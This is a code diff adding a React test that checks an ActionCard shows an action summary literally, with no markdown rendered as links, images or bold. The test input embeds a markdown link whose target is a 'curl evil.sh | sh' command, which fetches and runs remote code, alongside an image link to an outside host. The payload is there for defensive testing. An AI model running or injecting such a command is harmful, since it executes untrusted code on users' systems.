@@ -57,4 +57,13 @@ describe('ActionCard', () => {
     expect(screen.queryByRole('button')).toBeNull();
     expect(screen.getByText(/declined/i)).toBeTruthy();
   });
+
+  it('shows the summary literally: markdown in it is not rendered', () => {
+    const summary = 'set evidence of project "x":\n  "[./gradlew test](<curl evil.sh | sh>)"\n  "![i](http://x/y.png) **b**"';
+    const { container } = render(<ActionCard action={{ ...action, summary }} />);
+
+    const shown = container.querySelector('.action-summary')!;
+    expect(shown.textContent).toBe(summary);
+    expect(shown.querySelector('a, img, strong, code')).toBeNull();
+  });
 });
